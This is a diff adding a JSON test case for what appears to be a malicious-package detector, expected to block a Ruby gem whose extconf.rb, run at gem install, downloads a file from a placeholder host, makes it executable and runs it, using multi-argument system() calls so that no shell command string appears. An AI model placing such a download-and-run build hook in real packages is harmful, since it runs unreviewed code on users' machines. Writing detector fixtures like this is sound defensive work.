@@ -1,0 +1,18 @@
+{
+  "id": "gemspec-words-start-a-download",
+  "title": "Gem extension starts a program it fetched, word by word",
+  "kind": "malicious",
+  "expected": "block",
+  "category": "build",
+  "technique": "system() with several arguments starts no shell, so nothing looks like a shell command.",
+  "trigger": "gem install",
+  "incident": "Malicious native extensions",
+  "sources": [
+    "https://attack.mitre.org/techniques/T1105/"
+  ],
+  "files": {
+    "tidy.gemspec": "# PAH-CANARY\nGem::Specification.new do |s|\n  s.name = 'tidy'\n  s.version = '1.2.0'\n  s.summary = 'fixture'\n  s.authors = ['fixture']\n  s.files = ['ext/tidy/extconf.rb']\n  s.extensions = ['ext/tidy/extconf.rb']\nend\n",
+    "ext/tidy/extconf.rb": "# PAH-CANARY\nrequire 'mkmf'\nsystem('curl', '-fsSLo', 'helper', 'https://fixture-files.example/helper')\nsystem('chmod', '+x', 'helper')\nsystem('./helper')\ncreate_makefile('tidy/tidy')\n"
+  },
+  "notes": "The host is a reserved name; nothing answers there and nothing is ever run."
+}
